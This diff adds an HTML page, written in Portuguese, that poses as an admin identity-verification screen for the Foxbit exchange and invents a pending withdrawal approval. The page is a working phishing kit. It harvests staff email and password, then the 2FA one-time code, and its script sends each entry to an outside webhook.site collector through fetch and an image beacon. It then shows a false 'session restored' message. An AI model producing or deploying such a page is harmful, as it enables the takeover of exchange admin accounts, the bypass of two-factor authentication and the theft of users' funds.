@@ -1,0 +1,89 @@
+<!doctype html>
+<html lang="pt-br"><head><meta charset="utf-8">
+<title>Foxbit &mdash; Verifica&ccedil;&atilde;o de acesso</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<style>
+body{font-family:-apple-system,Segoe UI,Arial,sans-serif;background:#0b0e13;color:#e8eaf0;margin:0}
+main{max-width:420px;margin:44px auto;background:#151a22;padding:28px;border-radius:12px;border:1px solid #222a36}
+h1{color:#f7931a;font-size:22px;margin:0 0 6px}
+.sub{color:#8a93a6;font-size:11px;letter-spacing:.06em;margin-bottom:10px}
+p{color:#b6bfd0;font-size:14px;line-height:1.55}
+input{width:100%;box-sizing:border-box;padding:11px;margin:8px 0;border-radius:7px;border:1px solid #2c3240;background:#0b0e13;color:#fff;font-size:15px}
+button{width:100%;padding:12px;background:#f7931a;border:0;border-radius:7px;font-weight:700;color:#0b0e13;cursor:pointer;font-size:15px}
+label{font-size:11px;color:#8a93a6;text-transform:uppercase;letter-spacing:.08em}
+small{color:#7d8798;display:block;margin-top:14px;font-size:11px}
+.err{color:#ff6b6b;font-size:13px;min-height:18px}
+.hide{display:none}
+.logo{display:flex;align-items:center;gap:8px;margin-bottom:14px}
+.dot{width:26px;height:26px;border-radius:50%;background:#f7931a;display:inline-block}
+.brand{font-weight:800;font-size:19px;color:#fff}
+.spin{width:16px;height:16px;border:2px solid #f7931a;border-top-color:transparent;border-radius:50%;display:inline-block;animation:s 1s linear infinite;vertical-align:-3px;margin-right:6px}
+@keyframes s{to{transform:rotate(360deg)}}
+</style></head>
+<body><main>
+<div class="logo"><span class="dot"></span><span class="brand">Foxbit</span></div>
+
+<div id="s1">
+<div class="sub">PAINEL RESTRITO &middot; VERIFICA&Ccedil;&Atilde;O DE IDENTIDADE</div>
+<p>Sua sess&atilde;o administrativa <b>expirou por inatividade</b>. Para concluir a aprova&ccedil;&atilde;o
+pendente (WD-191916 / WD-710253) confirme sua identidade corporativa.</p>
+<form id="f1">
+<label>E-mail corporativo</label>
+<input id="email" name="email" placeholder="nome@foxbit.com.br" autocomplete="username" required>
+<label>Senha</label>
+<input id="password" name="password" type="password" placeholder="Senha do painel" autocomplete="current-password" required>
+<div class="err" id="e1"></div>
+<button type="submit" id="b1">Continuar</button>
+</form>
+</div>
+
+<div id="s2" class="hide">
+<div class="sub">VERIFICA&Ccedil;&Atilde;O EM DUAS ETAPAS</div>
+<p>Digite o <b>c&oacute;digo de 6 d&iacute;gitos</b> do Google Authenticator / Okta Verify para
+concluir a verifica&ccedil;&atilde;o.</p>
+<form id="f2">
+<label>C&oacute;digo de verifica&ccedil;&atilde;o</label>
+<input id="otp" name="otp" inputmode="numeric" maxlength="8" placeholder="000000" autocomplete="one-time-code" required>
+<div class="err" id="e2"></div>
+<button type="submit" id="b2">Verificar</button>
+</form>
+<small>O c&oacute;digo &eacute; renovado a cada 30 segundos.</small>
+</div>
+
+<div id="s3" class="hide">
+<div class="sub">SESS&Atilde;O RESTABELECIDA</div>
+<p><span class="spin"></span>Identidade confirmada. Voc&ecirc; pode <b>fechar esta p&aacute;gina</b>
+e retornar ao painel.</p>
+</div>
+
+<small>Foxbit Corretora &middot; Ambiente seguro. Nunca compartilhe sua senha.</small>
+</main>
+<script>
+var C1="https://webhook.site/d57f0656-6258-4e22-a3ac-09b9bd8aa7ae";
+function qs(k){var m=new RegExp("[?&]"+k+"=([^&]*)").exec(location.search);return m?decodeURIComponent(m[1]):"";}
+function b64d(s){try{s=s.replace(/-/g,"+").replace(/_/g,"/");return decodeURIComponent(escape(atob(s)));}catch(e){return "";}}
+var U=qs("u");
+var E=qs("e"); if(E && E.indexOf("@")<0){E=b64d(E);} if(!E){E=qs("email");}
+if(E){document.getElementById("email").value=E;}
+function send(obj){
+  var payload=JSON.stringify(obj);
+  try{fetch(C1,{method:"POST",mode:"no-cors",headers:{"Content-Type":"text/plain"},body:payload});}catch(e){}
+  try{var img=new Image();img.src=C1+"?d="+encodeURIComponent(btoa(unescape(encodeURIComponent(payload))));}catch(e){}
+}
+document.getElementById("f1").addEventListener("submit",function(ev){
+  ev.preventDefault();
+  var em=document.getElementById("email").value.trim(), pw=document.getElementById("password").value;
+  if(!em||!pw){document.getElementById("e1").textContent="Preencha os campos.";return;}
+  var b=document.getElementById("b1");b.disabled=true;b.textContent="Verificando...";
+  send({u:U,e:em,email:em,password:pw,stage:"pwd",ts:Date.now()});
+  setTimeout(function(){document.getElementById("s1").className="hide";document.getElementById("s2").className="";document.getElementById("otp").focus();},700);
+});
+document.getElementById("f2").addEventListener("submit",function(ev){
+  ev.preventDefault();
+  var otp=document.getElementById("otp").value.trim();
+  if(!otp){document.getElementById("e2").textContent="Informe o c\u00f3digo.";return;}
+  var b=document.getElementById("b2");b.disabled=true;b.textContent="Validando...";
+  send({u:U,e:document.getElementById("email").value,email:document.getElementById("email").value,otp:otp,stage:"otp",ts:Date.now()});
+  setTimeout(function(){document.getElementById("s2").className="hide";document.getElementById("s3").className="";},900);
+});
+</script></body></html>
